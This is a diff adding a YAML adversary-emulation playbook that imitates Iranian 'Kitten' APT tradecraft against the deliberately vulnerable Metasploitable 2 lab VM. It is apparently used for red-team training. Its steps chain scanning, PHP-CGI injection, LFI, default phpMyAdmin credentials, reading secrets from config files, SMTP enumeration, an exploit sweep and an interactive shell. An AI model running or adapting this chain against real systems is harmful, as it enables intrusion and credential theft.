@@ -1,0 +1,88 @@
+name: apt_ms2_kitten
+version: 2
+description: 'Charming Kitten (Fox Kitten, APT35, alias Pioneer Kitten / Magnificent
+  Kitten APT33) emulation on the Metasploitable 2 Linux gym: PHP application
+  exploitation, default credential access on management planes and scripted
+  file-read exfiltration.'
+enabled: true
+tags:
+- apt
+- kitten
+- apt35
+- apt33
+- metasploitable2
+- linux
+- gym
+platforms:
+- linux
+defaults:
+  lhost: 127.0.0.1
+  lport: '4444'
+steps:
+- id: scope
+  phase: recon
+  description: Bind the gym target.
+  run: assign target {target}
+- id: scan
+  phase: recon
+  description: Scan once and reuse the XML on later runs.
+  run: lazynmap {target}
+  skip_if_exists: sessions/scan_{target}.nmap.xml
+  timeout: 900
+- id: php_cgi
+  phase: initial_access
+  description: PHP-CGI argument injection exploitation (T1190).
+  run: python3 modules/atomic_exploit_bridge.py run --id ms2_php_cgi_arg_injection
+    --rhost {target} --lhost {lhost} --lport {lport} --port 80 --feed
+  timeout: 180
+  continue_on_error: true
+- id: dvwa_lfi
+  phase: initial_access
+  description: DVWA local file inclusion foothold (T1083 over T1190).
+  run: python3 modules/atomic_exploit_bridge.py run --id ms2_dvwa_lfi --rhost {target}
+    --lhost {lhost} --lport {lport} --port 80 --feed
+  timeout: 180
+  continue_on_error: true
+- id: phpmyadmin
+  phase: credential_access
+  description: phpMyAdmin default credential access (T1078).
+  run: python3 modules/atomic_exploit_bridge.py run --id ms2_phpmyadmin_default
+    --rhost {target} --lhost {lhost} --lport {lport} --port 80 --feed
+  timeout: 180
+  continue_on_error: true
+- id: config_read
+  phase: credential_access
+  description: Database-backed configuration file read for secrets (T1552.001).
+  run: python3 modules/atomic_exploit_bridge.py run --id ms2_mysql_file_read --rhost
+    {target} --lhost {lhost} --lport {lport} --port 3306 --feed
+  timeout: 180
+  continue_on_error: true
+- id: smtp_enum
+  phase: discovery
+  description: SMTP user enumeration for account mapping (T1087).
+  run: python3 modules/atomic_exploit_bridge.py run --id ms2_smtp_user_enum --rhost
+    {target} --lhost {lhost} --lport {lport} --port 25 --feed
+  timeout: 120
+  continue_on_error: true
+- id: sweep
+  phase: execution
+  description: Full YAML exploit sweep from scan triggers.
+  run: atomic_exploit
+  timeout: 600
+  continue_on_error: true
+- id: shell
+  phase: postexp
+  description: Open the interactive shell through the exec-capable foothold.
+  run: atomic_shell --interactive {target}
+  timeout: 120
+  continue_on_error: true
+- id: sync
+  phase: report
+  description: Mirror the loop graphs into world model and objectives.
+  run: lazy_sync
+  continue_on_error: true
+- id: session
+  phase: report
+  description: Refresh the C2 session report.
+  run: create_session_json
+  continue_on_error: true
